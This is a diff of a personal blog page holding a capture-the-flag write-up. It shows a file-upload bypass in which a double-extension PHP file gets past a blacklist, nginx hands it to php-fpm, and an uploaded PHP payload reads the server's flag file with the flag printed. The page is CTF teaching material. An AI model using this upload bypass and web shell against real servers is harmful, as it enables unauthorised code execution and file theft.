@@ -26,34 +26,34 @@
 <p>response headers: <code>nginx/1.29.6</code>. php behind php-fpm.</p>
 <h2>double extension bypass</h2>
 <p>blacklist catches <code>.php</code> but not <code>.png.php</code> — double extension, <code>.php</code> at the end:</p>
-<pre class="codehilite"><code class="language-bash">curl -X POST http://target/upload.php \
-  -F &quot;logo=@shell.png.php;filename=logo.png.php;type=image/png&quot;
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code>curl<span style="color: #666"> </span>-X<span style="color: #666"> </span>POST<span style="color: #666"> </span>http://target/upload.php<span style="color: #666"> </span><span style="color: #ED9D13">\</span>
+<span style="color: #666">  </span>-F<span style="color: #666"> </span><span style="color: #ED9D13">"logo=@shell.png.php;filename=logo.png.php;type=image/png"</span>
+</code></pre></div>
 
-<pre class="codehilite"><code>uploads/eb2147904c0856c967a2d2afa62559b7/logo.png.php
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code><span style="color: #D0D0D0">uploads/eb2147904c0856c967a2d2afa62559b7/logo.png.php</span>
+</code></pre></div>
 
 <p>uploaded. nginx's <code>location ~ \.php$</code> block matches <code>.php</code> anywhere in the filename and hands it to php-fpm.</p>
 <h2>does it execute?</h2>
-<pre class="codehilite"><code class="language-bash">curl -sv &quot;http://target/uploads/.../logo.png.php?cmd=id&quot;
-&lt; Content-Type: text/html; charset=UTF-8
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code>curl<span style="color: #666"> </span>-sv<span style="color: #666"> </span><span style="color: #ED9D13">"http://target/uploads/.../logo.png.php?cmd=id"</span>
+&lt;<span style="color: #666"> </span>Content-Type:<span style="color: #666"> </span>text/html<span style="color: #D0D0D0">;</span><span style="color: #666"> </span><span style="color: #40FFFF">charset</span><span style="color: #D0D0D0">=</span>UTF-8
+</code></pre></div>
 
 <p><code>text/html</code> not <code>image/png</code> — it's executing. but output is just PNG header bytes, command functions are disabled:</p>
-<pre class="codehilite"><code>disable_functions: exec,passthru,shell_exec,system,proc_open,popen
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code>disable_functions: exec,passthru,shell_exec,system,proc_open,popen
+</code></pre></div>
 
 <h2>file read</h2>
 <p><code>file_get_contents()</code> works. prepend PNG magic bytes (<code>\x89PNG\r\n\x1a\n</code>) to pass the image check, upload this:</p>
-<pre class="codehilite"><code class="language-php">&lt;?php
-echo implode(', ', scandir('/'));
-echo file_get_contents('/flag-33ebe70a06a4017da2c4a910cf2aa95f.txt');
-?&gt;
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code><span style="color: #FF3A3A; font-weight: bold">&lt;?php</span>
+<span style="color: #6EBF26; font-weight: bold">echo</span> <span style="color: #2FBCCD">implode</span><span style="color: #D0D0D0">(</span><span style="color: #ED9D13">', '</span><span style="color: #D0D0D0">,</span> <span style="color: #2FBCCD">scandir</span><span style="color: #D0D0D0">(</span><span style="color: #ED9D13">'/'</span><span style="color: #D0D0D0">));</span>
+<span style="color: #6EBF26; font-weight: bold">echo</span> <span style="color: #2FBCCD">file_get_contents</span><span style="color: #D0D0D0">(</span><span style="color: #ED9D13">'/flag-33ebe70a06a4017da2c4a910cf2aa95f.txt'</span><span style="color: #D0D0D0">);</span>
+<span style="color: #FF3A3A; font-weight: bold">?&gt;</span>
+</code></pre></div>
 
-<pre class="codehilite"><code class="language-bash">curl &quot;http://target/uploads/.../f.png.php&quot;
-MetaCTF{ju5t_a_b17_0f_f1l3_3x3cut10n_a5_a_tr3at}
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code>curl<span style="color: #666"> </span><span style="color: #ED9D13">"http://target/uploads/.../f.png.php"</span>
+MetaCTF<span style="color: #D0D0D0">{</span>ju5t_a_b17_0f_f1l3_3x3cut10n_a5_a_tr3at<span style="color: #D0D0D0">}</span>
+</code></pre></div>
 
 <p><code>scandir('/')</code> found the randomized flag filename. gg.</p></article><section class='box' id='comments' data-post='7'><noscript>comments need javascript.</noscript></section>
 <footer><hr>this page is best viewed in anything, at any resolution.<br>hand-made, no trackers. js only for the visitor counter and blog comments. &copy; 2026 riverxia &middot; <a href="https://github.com/TogiFerretFerret/Profile-Website">source</a></footer>
